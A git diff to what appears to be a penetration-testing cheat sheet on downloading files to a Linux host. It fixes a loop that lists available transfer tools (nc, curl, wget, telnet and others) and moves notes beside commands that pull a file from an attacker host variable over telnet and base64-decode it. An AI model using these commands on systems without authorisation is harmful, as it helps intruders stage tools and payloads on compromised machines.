@@ -13,7 +13,7 @@
 
 **(identify supported options - Linux - file download - terminal)**
 ```
-tools=("bash" "curl" "lwp-download" "nc" "nc.traditional" "nmap" "openssl" "pip" "*telnet" "wget"); echo '[*] teminal - file download - available options'; for tool in $tools; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done;
+tools=("bash" "curl" "lwp-download" "nc" "nc.traditional" "nmap" "openssl" "pip" "*telnet" "wget"); echo '[*] teminal - file download - available options'; for tool in ${tools[@]}; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done;
 ```
 
 ## `bash` (HTTP)
@@ -412,15 +412,15 @@ export RFILE=testfile_200MB;
 { sleep 3; echo -e "GET $ATT_PATH$RFILE.b64 HTTP/1.1\nHost: $ATT_HOST:$ATT_PORT\n\n"; sleep 3 } | telnet $ATT_HOST $ATT_PORT | tail -n 1 > "$PWD/$RFILE.b64";
 ```
 
+**NOTES**:
+  * base64-encoding taget file, due to bash issues (null byte transmission)
+  * adjust sleep timers, if needed (depending on environment and file size)
+
 **5. [CLIENT] base64-decode file**
 
 ```
 cat $PWD/$RFILE.b64 | base64 -d $PWD/$RFILE; rm $PWD/$RFILE.b64; md5sum $PWD/$RFILE;
 ```
-
-**NOTES**:
-  * base64-encoding taget file, due to bash issues (null byte transmission)
-  * adjust sleep timers, if needed (depending on environment and file size)
 
 <p align="center">
   <kbd>
